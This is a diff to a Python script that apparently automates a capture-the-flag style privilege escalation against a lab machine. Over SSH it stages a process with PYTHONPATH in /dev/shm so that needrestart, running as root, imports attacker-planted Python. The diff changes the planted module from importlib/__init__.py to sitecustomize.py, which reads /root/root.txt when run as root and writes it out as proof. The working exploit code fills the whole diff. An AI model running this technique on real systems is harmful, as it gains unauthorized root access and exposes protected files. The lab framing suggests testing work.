@@ -191,7 +191,7 @@ def main() -> None:
     # in /dev/shm, which remains inside this target's isolated PID namespace.
     setup = r"""set -eu
 dir=/dev/shm/ttp-conversor-pypath
-mkdir -p "$dir/importlib"
+mkdir -p "$dir"
 cat > "$dir/hold.py" <<'PY'
 import os
 import pathlib
@@ -206,7 +206,7 @@ setsid nohup env PYTHONPATH="$dir" /usr/bin/python3 "$dir/hold.py" >"$dir/hold.l
 echo $! > "$dir/hold.pid"
 sleep 2
 kill -0 "$(cat "$dir/hold.pid")"
-cat > "$dir/importlib/__init__.py" <<'PY'
+cat > "$dir/sitecustomize.py" <<'PY'
 import os
 if os.geteuid() == 0:
     with open("/root/root.txt", "r", encoding="utf-8") as source:
@@ -214,7 +214,7 @@ if os.geteuid() == 0:
     with open("/tmp/ttp-conversor-root-proof", "w", encoding="utf-8") as proof:
         proof.write(value + "\\n")
 PY
-test -s "$dir/importlib/__init__.py"
+test -s "$dir/sitecustomize.py"
 """
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
@@ -245,7 +245,7 @@ perl -MProc::ProcessTable -e '
     print("NEEDRESTART STDERR:", escalate.stderr[-3000:], flush=True)
     proof = ssh("cat /tmp/ttp-conversor-root-proof", timeout=30)
     assert proof.returncode == 0 and proof.stdout.strip() == ROOT_FLAG, (
-        "needrestart did not load the root-context importlib module; "
+        "needrestart did not load the root-context sitecustomize module; "
         "verify the PYTHONPATH process scan and /dev/shm staging",
         escalate.stdout[-1500:], escalate.stderr[-1500:], proof.stdout, proof.stderr,
     )
